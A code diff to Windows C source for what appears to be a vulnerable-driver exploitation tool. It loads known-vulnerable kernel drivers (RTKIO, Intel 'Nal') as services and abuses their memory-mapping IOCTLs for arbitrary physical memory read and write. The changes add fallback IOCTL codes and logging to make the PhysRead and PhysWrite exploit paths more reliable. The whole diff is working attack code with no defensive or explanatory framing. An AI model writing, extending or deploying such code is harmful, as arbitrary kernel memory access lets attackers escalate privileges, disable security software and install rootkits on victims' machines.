@@ -692,14 +692,14 @@ static HANDLE g_hDev = INVALID_HANDLE_VALUE;
 #define IOCTL_RTKIO_MAP    CTL_CODE(0x8000, 0x800, METHOD_BUFFERED, FILE_ANY_ACCESS)
 #define IOCTL_RTKIO_UNMAP  CTL_CODE(0x8000, 0x801, METHOD_BUFFERED, FILE_ANY_ACCESS)
 
-#pragma pack(push,1)
 typedef struct { ULONG_PTR PhysAddr; ULONG Size; } RTKIO_MAP_IN;
 typedef struct { ULONG_PTR PhysAddr; ULONG_PTR MappedVA; ULONG Size; } RTKIO_MAP_OUT;
 typedef struct { ULONG_PTR PhysAddr; ULONG_PTR MappedVA; ULONG Size; } RTKIO_UNMAP_IN;
+#define IOCTL_RTKIO_MAP2   CTL_CODE(0x8000, 0x812, METHOD_BUFFERED, FILE_ANY_ACCESS)
+#define IOCTL_RTKIO_UNMAP2 CTL_CODE(0x8000, 0x813, METHOD_BUFFERED, FILE_ANY_ACCESS)
 typedef struct { ULONG_PTR Off; ULONG Size; ULONG Pad; } NAL_MAP_IN;
 typedef struct { ULONG_PTR Off; ULONG_PTR Kern; ULONG_PTR User; ULONG Size; } NAL_MAP_OUT;
 typedef struct { ULONG_PTR Off; ULONG_PTR Kern; ULONG_PTR User; ULONG Size; } NAL_UNMAP_IN;
-#pragma pack(pop)
 
 #define NAL_DEVICE_NAME  L"\\\\.\\Nal"
 #define NAL_SERVICE_NAME L"Nal"
@@ -716,16 +716,21 @@ typedef struct { ULONG_PTR MappedVA; } AMI_MAP_OUT;
 static BOOL SvcLoad(LPCWSTR path, LPCWSTR name)
 {
     SC_HANDLE scm = OpenSCManagerW(NULL, NULL, SC_MANAGER_CREATE_SERVICE);
-    if (!scm) return FALSE;
+    if (!scm) { LogFail(L"SvcLoad(%s): SCM open failed err=%lu", name, GetLastError()); return FALSE; }
     SC_HANDLE svc = CreateServiceW(scm, name, name, SERVICE_ALL_ACCESS,
         SERVICE_KERNEL_DRIVER, SERVICE_DEMAND_START, SERVICE_ERROR_NORMAL,
         path, NULL, NULL, NULL, NULL, NULL);
-    if (!svc && GetLastError()==ERROR_SERVICE_EXISTS)
+    DWORD ce = GetLastError();
+    if (!svc && ce==ERROR_SERVICE_EXISTS)
         svc = OpenServiceW(scm, name, SERVICE_ALL_ACCESS);
-    if (!svc) { CloseServiceHandle(scm); return FALSE; }
+    if (!svc) { LogFail(L"SvcLoad(%s): create/open failed err=%lu", name, ce); CloseServiceHandle(scm); return FALSE; }
     BOOL ok = StartServiceW(svc, 0, NULL);
-    if (!ok && GetLastError()!=ERROR_SERVICE_ALREADY_RUNNING)
-        { DeleteService(svc); CloseServiceHandle(svc); CloseServiceHandle(scm); return FALSE; }
+    DWORD se = GetLastError();
+    if (!ok && se!=ERROR_SERVICE_ALREADY_RUNNING) {
+        LogFail(L"SvcLoad(%s): StartService failed err=%lu", name, se);
+        DeleteService(svc); CloseServiceHandle(svc); CloseServiceHandle(scm); return FALSE;
+    }
+    LogOk(L"SvcLoad(%s): started OK", name);
     CloseServiceHandle(svc); CloseServiceHandle(scm);
     return TRUE;
 }
@@ -775,9 +780,17 @@ static BOOL PhysRead(ULONG_PTR pa, PVOID buf, ULONG sz)
         RTKIO_MAP_IN in = { alignPA, mapSz };
         RTKIO_MAP_OUT out = {0};
         BOOL ioc = DeviceIoControl(g_hDev, IOCTL_RTKIO_MAP, &in,sizeof(in), &out,sizeof(out), &ret, NULL);
+        DWORD e1 = GetLastError();
+        if (!ioc && e1 == ERROR_INVALID_PARAMETER) {
+            if(g_PhysDbg) LogInfo(L"RTKIO MAP1 err=87, trying alt IOCTL...");
+            memset(&out, 0, sizeof(out));
+            ioc = DeviceIoControl(g_hDev, IOCTL_RTKIO_MAP2, &in,sizeof(in), &out,sizeof(out), &ret, NULL);
+            e1 = GetLastError();
+        }
         if (g_PhysDbg) {
-            LogInfo(L"RTKIO MAP: ioctl=%s err=%lu ret=%lu VA=%llX",
-                ioc?L"OK":L"FAIL", GetLastError(), ret, (ULONG64)out.MappedVA);
+            LogInfo(L"RTKIO MAP: ioctl=%s err=%lu ret=%lu VA=%llX inSz=%u outSz=%u",
+                ioc?L"OK":L"FAIL", e1, ret, (ULONG64)out.MappedVA,
+                (UINT)sizeof(in), (UINT)sizeof(out));
         }
         if (!ioc) return FALSE;
         if (!out.MappedVA) { if(g_PhysDbg) LogFail(L"RTKIO MAP returned VA=0"); return FALSE; }
@@ -838,13 +851,18 @@ static BOOL PhysWrite(ULONG_PTR pa, PVOID buf, ULONG sz)
     if (g_VulnType == VULN_RTKIO) {
         RTKIO_MAP_IN in = { alignPA, mapSz };
         RTKIO_MAP_OUT out = {0};
-        if (!DeviceIoControl(g_hDev, IOCTL_RTKIO_MAP, &in,sizeof(in), &out,sizeof(out), &ret, NULL)) return FALSE;
+        if (!DeviceIoControl(g_hDev, IOCTL_RTKIO_MAP, &in,sizeof(in), &out,sizeof(out), &ret, NULL)) {
+            memset(&out,0,sizeof(out));
+            if (!DeviceIoControl(g_hDev, IOCTL_RTKIO_MAP2, &in,sizeof(in), &out,sizeof(out), &ret, NULL)) return FALSE;
+        }
         if (!out.MappedVA) return FALSE;
         __try { RtlCopyMemory((PVOID)(out.MappedVA+off), buf, sz); }
         __except(EXCEPTION_EXECUTE_HANDLER) { RTKIO_UNMAP_IN u={alignPA,out.MappedVA,mapSz};
-            DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL); return FALSE; }
+            DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL);
+            DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP2,&u,sizeof(u),NULL,0,&ret,NULL); return FALSE; }
         RTKIO_UNMAP_IN u={alignPA,out.MappedVA,mapSz};
         DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP,&u,sizeof(u),NULL,0,&ret,NULL);
+        DeviceIoControl(g_hDev,IOCTL_RTKIO_UNMAP2,&u,sizeof(u),NULL,0,&ret,NULL);
         return TRUE;
     }
     else if (g_VulnType == VULN_NAL) {
@@ -1049,10 +1067,13 @@ static BOOL TryLoadVulnDriver(LPCWSTR basePath, LPCWSTR fileName,
 {
     WCHAR fp[MAX_PATH];
     swprintf_s(fp,MAX_PATH,L"%s%s",basePath,fileName);
-    if (GetFileAttributesW(fp)==INVALID_FILE_ATTRIBUTES) return FALSE;
+    if (GetFileAttributesW(fp)==INVALID_FILE_ATTRIBUTES) {
+        LogFail(L"TryLoad(%s): file not found", svcName); return FALSE; }
     if (!SvcLoad(fp,svcName)) return FALSE;
     HANDLE h = CreateFileW(devName,GENERIC_READ|GENERIC_WRITE,0,NULL,OPEN_EXISTING,0,NULL);
-    if (h==INVALID_HANDLE_VALUE) { SvcUnload(svcName); return FALSE; }
+    if (h==INVALID_HANDLE_VALUE) {
+        LogFail(L"TryLoad(%s): device open failed err=%lu", svcName, GetLastError());
+        SvcUnload(svcName); return FALSE; }
     g_hDev=h; g_VulnType=type; return TRUE;
 }
 
